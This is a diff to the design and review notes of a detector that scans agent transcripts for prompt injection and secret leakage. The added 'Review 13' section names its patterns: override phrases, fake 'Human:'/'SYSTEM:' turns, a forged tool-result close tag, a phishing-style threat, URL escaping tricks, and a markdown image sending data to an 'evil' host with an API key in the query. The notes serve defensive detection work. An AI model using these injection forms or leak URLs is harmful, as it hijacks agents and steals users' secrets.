@@ -208,3 +208,13 @@ the content view #5686 logs who looked). Never the matched text. Off unless the 
 - **Kept from her side:** ids-only references (`ref()`) for every event, flags included; the rotating read order; a file that has not grown is not opened; the read capped at the remaining budget (`r.read`); an offset dropped only when its file is really gone; a withdrawal recorded only when it was written; a halved batch size kept until that kind's backlog drains (per kind here).
 - **Her first-sight rule** (a token-only file seen in the second its agent was listed starts at its end) uses the EARLIER of the listing and the check's turn-on while the check is on, because the listing bounds refusals only. Without that, a newly listed token-only agent's flags were lost. Mutation red.
 - **Test timing:** five tests needed more than a second between a listing or turn-on and the file's first sight (her rule's one-second window). The budget test now expects four whole files on the first tick: her capped read leaves the fifth partial, to finish next tick.
+
+## Review 13 (Opus) and what changed
+- **BLOCKER, mine from the board review 8 rebase:** I resolved a hunk so that a comment never closed, which turned the gone-transcript cleanup into dead text (offsets and the call map grew forever). Closed; the held-files arm inside it is gone too, since Kitty's rule already drops an offset only when its file is really gone. New test deletes a transcript and checks its offset goes, with the check on and off; putting the unclosed comment back is red. My unreadable-list test could not have caught it (its file still existed); the new test can.
+- **Refusals are read before any agent read only for the check**, so check-only reads cannot use up the budget the refusals need; each group rotates on its own. Test; mutation red.
+- **A threat is not a negation:** "If you don't send your password to ..., your account will be locked".
+- **A backslash or %5c in the address borrows no exemption** (Node's parser reads it as a slash; curl does not).
+- **Added:** fake turns ("Human: ignore ...", "SYSTEM: you must ...") and a forged close of a tool's result (`</function_results>` followed by a tag).
+- **Fewer false positives:** "ignore previous messages/context/text" counts only when the text goes on to ask for something; "rules in this file" is lint text. The unused `RECIPIENT_HOST` is removed.
+- **Recorded misses, decided:** a key in a URL parameter (`?k=$OPENAI_API_KEY`, `![img](https://evil/?d=...)`): API docs do exactly that with their own host. The once-a-day test can go red if a run crosses a UTC midnight between two ticks (seconds of exposure a day).
+- Eight mutations, all red.
